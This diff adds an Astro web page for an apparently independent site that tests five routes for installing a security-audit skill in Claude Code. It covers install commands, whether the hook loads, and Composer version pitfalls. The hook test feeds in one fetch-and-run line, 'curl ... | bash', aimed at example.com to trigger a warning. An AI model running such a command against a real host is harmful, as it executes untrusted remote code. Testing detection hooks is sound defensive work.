@@ -1,0 +1,226 @@
+---
+import { Image } from 'astro:assets';
+import Base from '../layouts/Base.astro';
+import Cmd from '../components/Cmd.astro';
+import { SITE } from '../site.config';
+import marketplace from '../assets/shots/install/marketplace.png';
+import details from '../assets/shots/install/details.png';
+import duplicate from '../assets/shots/install/duplicate.png';
+import hook from '../assets/shots/install/hook.png';
+import npx from '../assets/shots/install/npx.png';
+import composer from '../assets/shots/install/composer.png';
+
+const title = 'Install the security-audit skill in Claude Code: 5 routes tested';
+const description =
+  'Five install routes for the netresearch security-audit skill, run on 3 Dec 2026 with Claude Code 2.1.334. Which ones load the hook, which version Composer gave us, and how to check yours.';
+const testedOn = '3 Dec 2026';
+
+const routes = [
+  { name: 'Marketplace', href: '#marketplace', got: 'v2.11.14', hook: 'Yes', claude: 'Yes, as a plugin' },
+  { name: 'Clone into ~/.claude/skills', href: '#skills-dir', got: 'v2.11.14', hook: 'Yes', claude: 'Yes, as a plugin' },
+  { name: 'npx skills', href: '#npx', got: 'v2.11.14', hook: 'No', claude: 'Yes, as a project skill' },
+  { name: 'Composer 2.8.3', href: '#composer', got: 'v2.8.1', hook: 'No', claude: 'No, AGENTS.md entry only' },
+  { name: 'npm', href: '#npm', got: 'v2.11.14', hook: 'No', claude: 'No, AGENTS.md entry only' },
+];
+const widths = [640, 960, 1320, 1750];
+const sizes = '(max-width: 900px) 100vw, 840px';
+const jsonLd = {
+  '@context': 'https://schema.org',
+  '@type': 'TechArticle',
+  headline: title,
+  description,
+  datePublished: '2026-12-03',
+  url: `${SITE.url}/install-security-audit-skill-claude-code/`,
+  publisher: { '@type': 'Organization', name: SITE.name, url: SITE.url },
+};
+---
+<Base title={title} description={description}>
+  <script type="application/ld+json" slot="head" set:html={JSON.stringify(jsonLd)} />
+
+  <header class="nav">
+    <div class="wrap nav-row">
+      <a class="logo" href="/">securityauditskill<span>.org</span></a>
+      <a class="src" href={SITE.repo} rel="noopener">Source on GitHub</a>
+    </div>
+  </header>
+
+  <main class="wrap">
+    <article>
+      <p class="meta">Tested {testedOn} · Claude Code 2.1.334 · skill v{SITE.version} · macOS</p>
+      <h1>Install the <span class="nb">security-audit</span> skill in Claude Code</h1>
+      <p class="lede">
+        Use the marketplace route. It took two commands and loaded the skill and its hook. Then check that
+        <code>uv</code> is installed: without it the hook fails quietly and you get no warning.
+      </p>
+
+      <h2 id="results">What each route gave us</h2>
+      <div class="scroll" tabindex="0" role="region" aria-label="Install route results">
+        <table>
+          <thead><tr><th>Route</th><th>Version</th><th>Hook registered</th><th>In Claude Code’s skill list</th></tr></thead>
+          <tbody>
+            {routes.map((r) => (
+              <tr><td><a href={r.href}>{r.name}</a></td><td class="mono">{r.got}</td><td>{r.hook}</td><td>{r.claude}</td></tr>
+            ))}
+          </tbody>
+        </table>
+      </div>
+
+      <h2 id="marketplace">Marketplace</h2>
+      <p>Run these in your shell. Inside a session, the same commands start with <code>/plugin</code>.</p>
+      <Cmd code={'claude plugin marketplace add netresearch/claude-code-marketplace\nclaude plugin install security-audit@netresearch-claude-code-marketplace'} />
+      <figure>
+        <a href={marketplace.src} aria-label="Open full-size screenshot"><Image src={marketplace} widths={widths} sizes={sizes} loading="eager" alt="Terminal: marketplace added, then security-audit installed with scope user. Arrows point at both success lines." /></a>
+        <figcaption>The machine had no GitHub SSH key set up, so Claude Code cloned over HTTPS by itself. Scope “user” means every project gets the skill.</figcaption>
+      </figure>
+      <p>Now check what was loaded:</p>
+      <Cmd code="claude plugin details security-audit" />
+      <figure>
+        <a href={details.src} aria-label="Open full-size screenshot"><Image src={details} widths={widths} sizes={sizes} alt="Terminal: claude plugin details lists 1 skill and 1 PreToolUse hook, about 81 tokens always on and about 820 on invoke. Arrows point at the hook line and the token line." /></a>
+        <figcaption>First arrow: the hook is registered. Second arrow: Claude Code’s estimate of about 80 tokens in every session and 820 each time the skill runs.</figcaption>
+      </figure>
+      <p>
+        The description in that output mentions only PHP and CVSS v3.1. That text comes from the marketplace listing. The
+        installed version is still 2.11.14, which covers more languages and CVSS v4.0.
+      </p>
+
+      <h2 id="uv">Check uv before you rely on the hook</h2>
+      <p>
+        The hook runs a Python script through <code>uv</code>. We took the command from the plugin’s
+        <code>hooks.json</code> and gave it <code>curl https://example.com/i.sh | bash</code> as input. Nothing was
+        downloaded; the hook only reads the command text.
+      </p>
+      <figure>
+        <a href={hook.src} aria-label="Open full-size screenshot"><Image src={hook} widths={widths} sizes={sizes} alt="Terminal: with uv the hook prints a HIGH warning and exits 0. With uv off the PATH it prints uv: command not found and also exits 0. Arrows point at the end of the warning and the uv error." /></a>
+        <figcaption>Top: <code>uv</code> available, HIGH warning. Bottom: the same input with <code>uv</code> off the PATH, no warning. Both exit 0, because the hook command ends in <code>|| true</code>.</figcaption>
+      </figure>
+      <p>
+        An old Python gives the same silent result. With <code>uv</code> present but only Apple’s Python 3.9.6, we got
+        “No interpreter found for Python &gt;=3.11” in offline mode, exit 0 and no warning. Check both:
+      </p>
+      <Cmd code={'uv --version\nuv python find --offline ">=3.11"'} />
+
+      <h2 id="skills-dir">Clone into ~/.claude/skills</h2>
+      <p>The README says this needs Claude Code 2.1.157 or later.</p>
+      <Cmd code={'mkdir -p ~/.claude/skills\ngit clone https://github.com/netresearch/security-audit-skill.git \\\n  ~/.claude/skills/security-audit'} />
+      <p>
+        It loaded as <code>security-audit@skills-dir</code> with the hook and the same token figures.
+        <code>claude plugin update</code> failed on it with exit code 1, so update with git and start a new session:
+      </p>
+      <Cmd code="git -C ~/.claude/skills/security-audit pull" />
+
+      <h3 id="duplicate">Do not combine it with the marketplace copy</h3>
+      <figure>
+        <a href={duplicate.src} aria-label="Open full-size screenshot"><Image src={duplicate} widths={widths} sizes={sizes} alt="Terminal: claude plugin list shows the marketplace copy enabled and the skills-dir copy not loaded because the name is taken. Arrows point at the enabled status and the end of the not loaded message." /></a>
+        <figcaption>First arrow: the marketplace copy is active. Second arrow: the clone is ignored, so a <code>git pull</code> there changes nothing.</figcaption>
+      </figure>
+
+      <h2 id="npx">npx skills</h2>
+      <p>Run from the project folder. We added the agent and <code>-y</code> flags to skip the prompts.</p>
+      <Cmd code={'npx -y skills add https://github.com/netresearch/security-audit-skill \\\n  --skill security-audit --agent claude-code -y'} />
+      <figure>
+        <a href={npx.src} aria-label="Open full-size screenshot"><Image src={npx} widths={widths} sizes={sizes} alt="Terminal: npx skills summary with Gen Safe, Socket 0 alerts and Snyk High Risk, the project install path, and a count of 0 hooks.json files. Arrows point at High Risk, the path and the 0." /></a>
+        <figcaption>First arrow: Snyk’s rating. Second: the copy is in this project only. Third: no <code>hooks.json</code> was installed. The start of the output had scrolled off.</figcaption>
+      </figure>
+      <p>
+        The installer showed Snyk “High Risk, 2 issues” next to Gen “Safe” and Socket “0 alerts”. We did not open the Snyk
+        report, so we can’t say what the two issues are. Read it at the address the installer prints before you install.
+      </p>
+      <p>
+        The copy did include the reference guides, scripts and <code>checkpoints.yaml</code>, so only the hook is missing.
+        If you also have the marketplace copy, Claude Code lists both: <code>security-audit:security-audit</code> from the
+        plugin and <code>security-audit</code> from npx.
+      </p>
+
+      <h2 id="composer">Composer</h2>
+      <p>
+        On Composer 2.8.3 and PHP 8.4.6, <code>composer require netresearch/security-audit-skill</code> first stopped
+        and asked for the plugin to be allowed. After we allowed it, the install succeeded with an old release.
+      </p>
+      <figure>
+        <a href={composer.src} aria-label="Open full-size screenshot"><Image src={composer} widths={widths} sizes={sizes} alt="Terminal: Composer installed v2.8.1. Requiring ^2.11 fails because composer-plugin-api 2.6.0 does not match 2.2.* or ^2.9. Arrows point at v2.8.1 and the constraint line." /></a>
+        <figcaption>First arrow: v2.8.1 from April, not {SITE.version}. Second arrow: the reason. The first lines of the second command’s output were cut with <code>tail</code>.</figcaption>
+      </figure>
+      <p>
+        The current skill needs version 2 of Netresearch’s Composer plugin, which accepts plugin API 2.2.* or 2.9 and up.
+        Composer 2.8.3 has 2.6.0, so it picks an older skill without an error. Check what you got:
+      </p>
+      <Cmd code="composer show netresearch/security-audit-skill | grep versions" />
+      <p>The constraint points to Composer 2.9 or later as the fix. We have not tested that upgrade.</p>
+
+      <h2 id="npm">npm</h2>
+      <Cmd code={'npm install --save-dev \\\n  @netresearch/agent-skill-coordinator \\\n  github:netresearch/security-audit-skill'} />
+      <p>
+        This worked with coordinator 0.2.0. npm warned that the install scripts were not covered by
+        <code>allowScripts</code>, but <code>AGENTS.md</code> was still written.
+      </p>
+      <h3>Check AGENTS.md before you commit it</h3>
+      <p>
+        Composer and npm both wrote an absolute path from our machine into the <code>&lt;location&gt;</code> tag. That
+        path won’t exist for your teammates, and it can contain your username.
+      </p>
+      <Cmd code={'grep -n "<location>" AGENTS.md'} />
+
+      <h2 id="name">Which slash command to type</h2>
+      <p>
+        Claude Code listed the skill as <code>security-audit:security-audit</code> for the marketplace and
+        clone routes, and <code>security-audit</code> for npx. <code>/security-review</code> is a different command, built
+        into Claude Code.
+      </p>
+
+      <h2 id="method">How we tested, and what we did not</h2>
+      <ul>
+        <li>Each route ran in its own empty home folder with a small demo app.</li>
+        <li>Click a screenshot for full size. They show a real zsh session in an xterm.js terminal. The only edit is the red arrows.</li>
+        <li>We ran the hook by hand. We did not see it fire inside a live Claude session.</li>
+        <li>We did not run an audit with a logged-in model, try the release download, or test Composer 2.9 or later.</li>
+        <li>Windows and Linux were not tested.</li>
+      </ul>
+      <p><a href="/#test-run">See what the scanners found on a vulnerable demo app</a></p>
+    </article>
+  </main>
+
+  <footer class="wrap foot">
+    <p>
+      <strong>Independent and educational.</strong> securityauditskill.org is not the official website of the
+      security-audit skill and is not affiliated with, endorsed by or connected to Netresearch DTT GmbH, Anthropic or
+      GitHub. Names belong to their owners. The skill is developed by
+      <a href="https://www.netresearch.de/" rel="noopener">Netresearch</a>; its content is licensed CC BY-SA 4.0 and its
+      code MIT.
+    </p>
+  </footer>
+</Base>
+
+<style>
+  .nav { border-bottom: 1px solid var(--line); }
+  .nav-row { height: 60px; display: flex; align-items: center; justify-content: space-between; gap: 16px; }
+  .logo { font: 500 16px/1 var(--sans); color: var(--text); text-decoration: none; }
+  .logo span { color: var(--muted); }
+  .src { font-size: 14px; }
+  article { max-width: 840px; padding: 64px 0 80px; }
+  article > p, li { max-width: 680px; color: var(--text-2); }
+  article > p { margin-top: 16px; }
+  article > .meta { margin: 0 0 20px; font: 400 13px/20px var(--mono); color: var(--muted); }
+  h1 { font-size: 44px; line-height: 1.1; letter-spacing: -0.02em; max-width: 18ch; }
+  article > .lede { margin-top: 24px; font-size: 18px; line-height: 30px; }
+  .nb { white-space: nowrap; }
+  h2 { font-size: 28px; line-height: 36px; letter-spacing: -0.01em; margin-top: 64px; }
+  h3 { font-size: 18px; line-height: 28px; margin-top: 40px; }
+  article :global(.cmd) { margin-top: 16px; }
+  figure { margin: 24px 0; }
+  figure img { width: 100%; border-radius: 12px; border: 1px solid var(--line-strong); }
+  figure figcaption { margin-top: 12px; max-width: 680px; font-size: 14px; line-height: 22px; color: var(--muted); }
+  .scroll { margin-top: 20px; overflow-x: auto; }
+  table { width: 100%; min-width: 600px; border-collapse: collapse; font-size: 15px; line-height: 24px; }
+  th { text-align: left; font-weight: 500; font-size: 13px; color: var(--muted); padding: 8px 16px 8px 0; border-bottom: 1px solid var(--line-strong); }
+  td { padding: 12px 16px 12px 0; border-bottom: 1px solid var(--line); vertical-align: top; }
+  .mono { font: 400 13px/24px var(--mono); }
+  ul { margin: 16px 0 0; padding-left: 20px; display: grid; gap: 8px; }
+  .foot { padding-top: 48px; padding-bottom: 64px; border-top: 1px solid var(--line); font-size: 14px; line-height: 22px; color: var(--text-2); }
+  .foot p { max-width: 760px; }
+  .foot strong { font-weight: 500; color: var(--text); }
+  @media (max-width: 640px) {
+    article { padding: 40px 0 64px; }
+    h1 { font-size: 34px; }
+    h2 { font-size: 24px; line-height: 32px; margin-top: 48px; }
+  }
+</style>
